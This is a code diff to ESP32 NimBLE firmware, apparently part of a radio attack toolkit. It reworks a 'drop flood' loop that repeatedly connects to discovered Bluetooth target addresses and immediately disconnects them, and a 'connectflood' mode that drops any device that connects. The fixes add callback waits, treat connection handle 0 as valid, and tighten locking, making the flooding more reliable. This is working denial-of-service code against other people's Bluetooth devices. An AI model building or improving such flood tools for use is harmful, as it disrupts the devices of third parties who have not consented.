@@ -46,7 +46,22 @@ typedef struct {
 static drop_target_t s_drop_targets[8];
 static volatile int s_drop_count = 0;
 static volatile bool s_drop_conn_active = false;
+static volatile bool s_drop_conn_done = false;
 static volatile uint16_t s_drop_conn = 0;
+
+/*
+ * 等待 GAP 回调翻转标志（5ms 轮询）。回调运行在 NimBLE host 任务里，所以这里
+ * 必须持续让出 CPU；s_cancel 置位时立即返回，保证 stop 不被慢连接拖住。
+ * 注意：conn_handle == 0 是合法句柄，判断是否连接要看 *_active 标志而不是句柄为 0。
+ */
+static bool wait_flag(volatile bool *flag, bool want, uint32_t timeout_ms)
+{
+    int64_t deadline_us = esp_timer_get_time() + (int64_t)timeout_ms * 1000LL;
+    while (*flag != want && !s_cancel && esp_timer_get_time() < deadline_us) {
+        vTaskDelay(pdMS_TO_TICKS(5));
+    }
+    return *flag == want;
+}
 
 void mod_ble_extra_configure(mod_ble_extra_mode_t mode, uint16_t secs)
 {
@@ -165,9 +180,12 @@ static int drop_disc_cb(struct ble_gap_event *event, void *arg)
 static int drop_conn_cb(struct ble_gap_event *event, void *arg)
 {
     (void)arg;
-    if (event->type == BLE_GAP_EVENT_CONNECT && event->connect.status == 0) {
-        s_drop_conn = event->connect.conn_handle;
-        s_drop_conn_active = true;
+    if (event->type == BLE_GAP_EVENT_CONNECT) {
+        s_drop_conn_done = true;
+        if (event->connect.status == 0) {
+            s_drop_conn = event->connect.conn_handle;
+            s_drop_conn_active = true;
+        }
     } else if (event->type == BLE_GAP_EVENT_DISCONNECT) {
         s_drop_conn_active = false;
     }
@@ -223,22 +241,50 @@ static void drop_flood_loop(uint8_t own_addr_type, uint16_t secs)
         memcpy(addr.val, s_drop_targets[ti].val, 6);
         idx++;
         s_drop_conn_active = false;
+        s_drop_conn_done = false;
         s_drop_conn = 0;
         int rc = ble_gap_connect(own_addr_type, &addr, 2500, &cp, drop_conn_cb, NULL);
         if (rc == 0) {
-            uint16_t h = s_drop_conn;
-            vTaskDelay(pdMS_TO_TICKS(150));
-            if (h == 0 && s_drop_conn_active) {
-                h = s_drop_conn;
+            /*
+             * 等到 CONNECT 回调给出成功/失败结论（最多 3s），不再固定睡 150ms 就重试。
+             * 旧实现会在连接过程还没结束时再次 ble_gap_connect，反复拿到 BLE_HS_EALREADY
+             * 并把 errors 刷高；而且 h==0 被当成“没有连接”，conn_handle 0 永远不会被断开。
+             */
+            int64_t deadline_us = esp_timer_get_time() + 3000000LL;
+            while (!s_drop_conn_done && !s_cancel && esp_timer_get_time() < deadline_us) {
+                vTaskDelay(pdMS_TO_TICKS(10));
             }
-            if (h != 0) {
-                (void)ble_gap_terminate(h, BLE_ERR_REM_USER_CONN_TERM);
+            if (s_cancel) {
+                break;
             }
-            vTaskDelay(pdMS_TO_TICKS(120));
-            portENTER_CRITICAL(&s_lock);
-            s_st[MOD_BLE_EXTRA_DROP].sent++;
-            s_st[MOD_BLE_EXTRA_DROP].events++;
-            portEXIT_CRITICAL(&s_lock);
+            if (!s_drop_conn_done) {
+                (void)ble_gap_connect_cancel();
+                portENTER_CRITICAL(&s_lock);
+                s_st[MOD_BLE_EXTRA_DROP].errors++;
+                portEXIT_CRITICAL(&s_lock);
+                vTaskDelay(pdMS_TO_TICKS(20));
+                continue;
+            }
+            if (s_drop_conn_active) {
+                portENTER_CRITICAL(&s_lock);
+                s_st[MOD_BLE_EXTRA_DROP].sent++;
+                s_st[MOD_BLE_EXTRA_DROP].events++;
+                portEXIT_CRITICAL(&s_lock);
+                vTaskDelay(pdMS_TO_TICKS(150));
+                uint16_t h = s_drop_conn;
+                if (ble_gap_terminate(h, BLE_ERR_REM_USER_CONN_TERM) == 0) {
+                    (void)wait_flag(&s_drop_conn_active, false, 500);
+                } else {
+                    s_drop_conn_active = false;
+                }
+                vTaskDelay(pdMS_TO_TICKS(20));
+            } else {
+                /* 连接尝试失败（对端不可达/拒绝） */
+                portENTER_CRITICAL(&s_lock);
+                s_st[MOD_BLE_EXTRA_DROP].errors++;
+                portEXIT_CRITICAL(&s_lock);
+                vTaskDelay(pdMS_TO_TICKS(20));
+            }
         } else {
             portENTER_CRITICAL(&s_lock);
             s_st[MOD_BLE_EXTRA_DROP].errors++;
@@ -249,8 +295,10 @@ static void drop_flood_loop(uint8_t own_addr_type, uint16_t secs)
     if (disc_on) {
         (void)ble_gap_disc_cancel();
     }
-    if (s_drop_conn_active && s_drop_conn != 0) {
-        (void)ble_gap_terminate(s_drop_conn, BLE_ERR_REM_USER_CONN_TERM);
+    if (s_drop_conn_active) {
+        uint16_t h = s_drop_conn;
+        (void)ble_gap_terminate(h, BLE_ERR_REM_USER_CONN_TERM);
+        (void)wait_flag(&s_drop_conn_active, false, 300);
     }
     s_drop_conn_active = false;
 }
@@ -320,9 +368,16 @@ static void extra_task(void *arg)
     while (!s_cancel && (end_us == 0 || esp_timer_get_time() < end_us)) {
         /* connectflood：如果被连上了，立刻断开，继续广播 */
         if (mode == MOD_BLE_EXTRA_CONNECT && s_conn_active) {
-            (void)ble_gap_terminate(s_conn_handle, BLE_ERR_REM_USER_CONN_TERM);
-            s_conn_active = false;
-            vTaskDelay(pdMS_TO_TICKS(30));
+            /*
+             * 等 DISCONNECT 回调把 s_conn_active 清掉再继续。旧实现 terminate 后立刻
+             * 把标志清 false 并睡 30ms 就重新 ble_gap_adv_start，断开流程还没完成时
+             * 广播启动会失败（errors 增长）或广播状态与连接状态错位。
+             */
+            if (ble_gap_terminate(s_conn_handle, BLE_ERR_REM_USER_CONN_TERM) == 0) {
+                (void)wait_flag(&s_conn_active, false, 500);
+            } else {
+                s_conn_active = false;
+            }
             continue;
         }
         if (adv_on && s_adv_done) {
@@ -397,19 +452,26 @@ static void extra_task(void *arg)
     }
     if (s_conn_active) {
         (void)ble_gap_terminate(s_conn_handle, BLE_ERR_REM_USER_CONN_TERM);
+        (void)wait_flag(&s_conn_active, false, 300);
         s_conn_active = false;
     }
 finish:
-    portENTER_CRITICAL(&s_lock);
-    s_st[mode].running = false;
-    s_st[mode].done = true;
-    portEXIT_CRITICAL(&s_lock);
-    printf("EVT:task.state:{\"tool\":\"%s\",\"state\":\"%s\"}\n", owner, s_cancel ? "cancelled" : "done");
+    {
+        bool cancelled = s_cancel;
+        portENTER_CRITICAL(&s_lock);
+        s_st[mode].running = false;
+        s_st[mode].done = true;
+        s_cancel = false;
+        portEXIT_CRITICAL(&s_lock);
+        printf("EVT:task.state:{\"tool\":\"%s\",\"state\":\"%s\"}\n", owner,
+               cancelled ? "cancelled" : "done");
+    }
     chimera_radio_release(owner);
+    portENTER_CRITICAL(&s_lock);
     s_busy = false;
-    s_cancel = false;
-    s_active_mode = -1;
     s_task = NULL;
+    s_active_mode = -1;
+    portEXIT_CRITICAL(&s_lock);
     vTaskDelete(NULL);
     return;
 
@@ -417,11 +479,15 @@ fail:
     portENTER_CRITICAL(&s_lock);
     s_st[mode].running = false;
     s_st[mode].done = true;
+    s_cancel = false;
     portEXIT_CRITICAL(&s_lock);
+    printf("EVT:task.state:{\"tool\":\"%s\",\"state\":\"error\"}\n", owner);
+    chimera_radio_release(owner);
+    portENTER_CRITICAL(&s_lock);
     s_busy = false;
     s_active_mode = -1;
     s_task = NULL;
-    chimera_radio_release(owner);
+    portEXIT_CRITICAL(&s_lock);
     vTaskDelete(NULL);
 }
 
@@ -443,25 +509,32 @@ esp_err_t mod_ble_extra_start(mod_ble_extra_mode_t mode)
     }
 
     portENTER_CRITICAL(&s_lock);
+    if (s_busy) {
+        portEXIT_CRITICAL(&s_lock);
+        return ESP_ERR_INVALID_STATE;
+    }
     memset(&s_st[mode], 0, sizeof(s_st[mode]));
     s_st[mode].running = true;
     s_st[mode].done = false;
     s_st[mode].secs = s_secs;
-    portEXIT_CRITICAL(&s_lock);
-
     s_busy = true;
     s_cancel = false;
+    portEXIT_CRITICAL(&s_lock);
+
     s_conn_active = false;
     s_adv_done = false;
     if (mode == MOD_BLE_EXTRA_DROP) {
         s_drop_count = 0;
         s_drop_conn_active = false;
+        s_drop_conn_done = false;
     }
     s_active_mode = (int)mode;
     if (xTaskCreate(extra_task, "ble_extra", EXTRA_TASK_STACK, NULL, EXTRA_TASK_PRIO, &s_task) != pdPASS) {
+        portENTER_CRITICAL(&s_lock);
         s_busy = false;
         s_active_mode = -1;
         s_st[mode].running = false;
+        portEXIT_CRITICAL(&s_lock);
         chimera_radio_release(owner);
         return ESP_ERR_NO_MEM;
     }
